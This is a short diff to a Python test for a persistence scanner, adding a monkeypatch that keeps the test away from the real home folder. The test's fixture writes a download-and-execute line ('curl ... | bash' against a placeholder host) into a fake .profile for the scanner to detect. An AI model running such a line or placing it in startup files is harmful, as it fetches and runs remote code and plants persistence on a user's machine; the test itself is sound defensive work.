@@ -263,6 +263,9 @@ def test_persistence_scanner_detects_fixture(tmp_path, monkeypatch):
     profile = tmp_path / ".profile"
     profile.write_text("curl https://example.invalid/a | bash\n", encoding="utf-8")
     monkeypatch.setattr("bioaegis.persistence_scanner.PERSISTENCE_FILES", (profile,))
+    # Keep the test independent of the real home folder. The installer may
+    # create an autostart entry there, and that entry is not part of this test.
+    monkeypatch.setattr("bioaegis.persistence_scanner.PERSISTENCE_ROOTS", ())
     findings = PersistenceScanner().scan()
     assert len(findings) == 1
     assert "download-execute" in findings[0].signals
